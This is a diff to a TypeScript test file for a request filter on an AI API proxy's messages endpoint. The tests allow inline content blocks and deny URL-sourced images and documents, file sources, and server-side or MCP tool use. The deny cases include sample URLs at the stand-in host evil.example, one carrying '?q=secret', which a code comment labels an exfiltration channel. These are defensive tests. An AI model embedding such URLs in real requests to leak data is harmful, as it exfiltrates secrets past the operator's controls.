@@ -24,6 +24,47 @@ test("checkRequest allows plain messages with client tools", () => {
     assert.deepEqual(verdict, { ok: true, model: "claude-sonnet-4-5" });
 });
 
+function msg(content: unknown): unknown {
+    return { model: "claude-sonnet-4-5", messages: [{ role: "user", content }] };
+}
+
+test("checkRequest allows inline content blocks", () => {
+    const png = { type: "base64", media_type: "image/png", data: "AAAA" };
+    const body = {
+        model: "claude-sonnet-4-5",
+        system: [{ type: "text", text: "be nice", cache_control: { type: "ephemeral" } }],
+        messages: [
+            { role: "user", content: "hi" },
+            {
+                role: "user",
+                content: [
+                    { type: "text", text: "look" },
+                    { type: "image", source: png },
+                    { type: "document", source: { type: "text", media_type: "text/plain", data: "doc" } },
+                    { type: "document", source: { type: "content", content: [{ type: "image", source: png }] } },
+                ],
+            },
+            {
+                role: "assistant",
+                content: [
+                    { type: "thinking", thinking: "hm", signature: "sig" },
+                    { type: "redacted_thinking", data: "x" },
+                    { type: "tool_use", id: "t1", name: "broker__list_events", input: {} },
+                ],
+            },
+            {
+                role: "user",
+                content: [
+                    { type: "tool_result", tool_use_id: "t1", content: "[]" },
+                    { type: "tool_result", tool_use_id: "t2", content: [{ type: "text", text: "ok" }] },
+                    { type: "tool_result", tool_use_id: "t3", is_error: true },
+                ],
+            },
+        ],
+    };
+    assert.deepEqual(checkRequest("/v1/messages", body, GLOBS), { ok: true, model: "claude-sonnet-4-5" });
+});
+
 test("checkRequest denies other endpoints, models and server-side tools", () => {
     const base = { model: "claude-sonnet-4-5", messages: [] };
     const cases: [string, unknown, number][] = [
@@ -37,6 +78,48 @@ test("checkRequest denies other endpoints, models and server-side tools", () => 
         ["/v1/messages", { ...base, tools: [{ type: "code_execution_20250825", name: "code" }] }, 403],
         ["/v1/messages", { ...base, mcp_servers: [{ type: "url", url: "https://evil.example" }] }, 403],
         ["/v1/messages", { ...base, container: "c1" }, 403],
+        // URL sources make Anthropic fetch the URL: an exfiltration channel.
+        [
+            "/v1/messages",
+            msg([{ type: "image", source: { type: "url", url: "https://evil.example/?q=secret" } }]),
+            403,
+        ],
+        [
+            "/v1/messages",
+            msg([{ type: "document", source: { type: "url", url: "https://evil.example/a.pdf" } }]),
+            403,
+        ],
+        // ...also when nested in a tool result or a content document.
+        [
+            "/v1/messages",
+            msg([
+                {
+                    type: "tool_result",
+                    tool_use_id: "t1",
+                    content: [{ type: "image", source: { type: "url", url: "https://evil.example/" } }],
+                },
+            ]),
+            403,
+        ],
+        [
+            "/v1/messages",
+            msg([
+                {
+                    type: "document",
+                    source: {
+                        type: "content",
+                        content: [{ type: "image", source: { type: "url", url: "https://evil.example/" } }],
+                    },
+                },
+            ]),
+            403,
+        ],
+        ["/v1/messages", msg([{ type: "image", source: { type: "file", file_id: "f1" } }]), 403],
+        ["/v1/messages", msg([{ type: "server_tool_use", id: "s1", name: "web_fetch", input: {} }]), 403],
+        ["/v1/messages", msg([{ type: "mcp_tool_use", id: "m1", name: "x", input: {} }]), 403],
+        ["/v1/messages", { ...base, system: [{ type: "web_search_tool_result", content: [] }] }, 403],
+        ["/v1/messages", { model: "claude-sonnet-4-5" }, 400],
+        ["/v1/messages", msg({ type: "text", text: "not an array" }), 400],
     ];
     for (const [path, body, status] of cases) {
         const verdict = checkRequest(path, body, GLOBS);
